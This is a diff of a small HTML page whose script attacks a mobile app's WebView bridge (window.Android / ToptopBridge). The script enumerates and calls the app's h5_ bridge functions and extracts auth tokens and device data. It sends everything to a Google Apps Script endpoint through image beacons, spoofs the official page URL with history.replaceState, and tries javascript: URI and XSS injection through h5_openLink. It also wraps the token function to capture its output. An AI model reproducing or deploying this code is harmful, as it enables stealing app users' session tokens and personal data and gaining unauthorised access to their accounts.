@@ -1,17 +1,75 @@
-<!DOCTYPE html><html><body style="background:#000;color:#fff;font-family:sans-serif;padding:30px">
-<h1>g2</h1>
+<!DOCTYPE html><html><body style="background:#000;color:#fff;font-family:monospace;padding:16px;font-size:12px">
+<h1>p6</h1>
 <script>
 (function(){
   var APPS="https://script.google.com/macros/s/AKfycbzCcSByGQ8RerxCccr3t5KP-GZKgRC19sZbTOZ4uNLVYppzycmBE5Cqfx9SMW5xdHl0/exec";
-  function send(t,d){(new Image()).src=APPS+"?d="+encodeURIComponent(JSON.stringify({t:t,d:d,href:location.href}));}
+  function send(t,d){try{(new Image()).src=APPS+"?d="+encodeURIComponent(JSON.stringify({t:t,d:d}));}catch(e){}}
+  var A = window.Android || window.ToptopBridge;
+  if(!A){ send("nb",{ua:navigator.userAgent}); return; }
+
+  // ===== ١) جرد أي دوال الجسر تعمل فعلاً من github.io (وليس فقط h5_obtain*) =====
+  var all = [], works = [], blocks = [];
+  try { for (var k in A) { if (k.indexOf("h5_") === 0) all.push(k); } } catch(e){}
+  all.forEach(function(n){
+    try {
+      var r = A[n]();
+      works.push(n + ":" + (r === undefined ? "u" : typeof r));
+    } catch(e) {
+      var msg = String(e.message || e);
+      if (msg.indexOf("Method not found") === -1) {
+        blocks.push(n + "::" + msg.slice(0, 60));
+      }
+    }
+  });
+  send("works", works.slice(0, 80));
+  send("other_errs", blocks.slice(0, 40));
+
+  // ===== ٢) history.replaceState — تمويه الأصل =====
+  try { history.replaceState({}, "", "https://m.toptop.net/universal/rule.html"); } catch(e){}
   setTimeout(function(){
-    var A=window.Android||window.ToptopBridge;
-    send("g2_probe",{a:typeof window.Android,tb:typeof window.ToptopBridge,ua:navigator.userAgent});
-    if(!A)return;
-    try{ send("g2_dev", A.h5_obtainDeviceInfo()); }catch(e){ send("g2_dev_e", String(e)); }
-    try{ send("g2_phn", A.h5_obtainPhoneMessage()); }catch(e){ send("g2_phn_e", String(e)); }
-    try{ send("g2_tok", A.h5_obtainToken()); }catch(e){ send("g2_tok_e", String(e)); }
-  }, 2000);
+    try {
+      A.h5_obtainToken(function(r){ send("replace_tok", r === undefined ? "u" : String(r).slice(0, 300)); });
+    } catch(e) { send("replace_e", String(e.message || e).slice(0, 120)); }
+    try {
+      A.h5_obtainDeviceInfo(function(r){ send("replace_dev", r === undefined ? "u" : JSON.stringify(r).slice(0, 300)); });
+    } catch(e) { send("replace_dev_e", String(e.message || e).slice(0, 120)); }
+  }, 800);
+
+  // ===== ٣) h5_loginVerify — دالة تحقق الدخول. لم تُختبر أبداً =====
+  setTimeout(function(){
+    ["h5_loginVerify","h5_openLink","h5_open","h5_share","h5_sendMsg","h5_mail","h5_toPayDialog"].forEach(function(n){
+      if (typeof A[n] !== "function") { send("miss", n); return; }
+      try {
+        var r = A[n]({}, function(x){ send("cb_" + n, x === undefined ? "u" : JSON.stringify(x).slice(0, 200)); });
+        send("call_" + n, r === undefined ? "u" : (typeof r === "object" ? JSON.stringify(r).slice(0, 200) : String(r).slice(0, 200)));
+      } catch(e) { send("call_" + n + "_e", String(e.message || e).slice(0, 120)); }
+    });
+  }, 1600);
+
+  // ===== ٤) h5_openLink مع javascript: URI =====
+  setTimeout(function(){
+    try { A.h5_openLink("javascript:new Image().src='" + APPS + "?d=JSUri_hit'"); } catch(e) { send("jsuri_e", String(e).slice(0, 100)); }
+    try { A.h5_openLink("https://m.toptop.net/universal/rule.html?type=><img src=x onerror=\"new Image().src='" + APPS + "?d=XSS_on_rule'\">"); } catch(e) { send("ol_xss_e", String(e).slice(0, 100)); }
+  }, 2600);
+
+  // ===== ٥) فتح الصفحة الرسمية مباشرة عبر الجسر (نرى هل الجسر يصير كامل) =====
+  setTimeout(function(){
+    try { A.h5_openNewWebView({url: "https://m-test.toptop.net/universal/Offline-package-testing.html?fullPage=true&removeSafeArea=1"}); send("ow_opened", 1); } catch(e) { send("ow_opened_e", String(e).slice(0, 100)); }
+  }, 3200);
+
+  // ===== ٦) محاولة اعتراض الدوال التي تعمل عبر Proxy =====
+  setTimeout(function(){
+    try {
+      var orig = A.h5_obtainToken;
+      A.h5_obtainToken = function(){
+        var r = orig.apply(this, arguments);
+        send("proxied_tok", r === undefined ? "u" : String(r).slice(0, 300));
+        return r;
+      };
+      // نستدعي بعد التغليف
+      try { A.h5_obtainToken(function(x){ send("proxy_cb", String(x).slice(0, 200)); }); } catch(e){ send("proxy_e", String(e).slice(0, 100)); }
+    } catch(e){ send("proxy_wrap_e", String(e).slice(0, 100)); }
+  }, 4000);
 })();
 </script>
 </body></html>
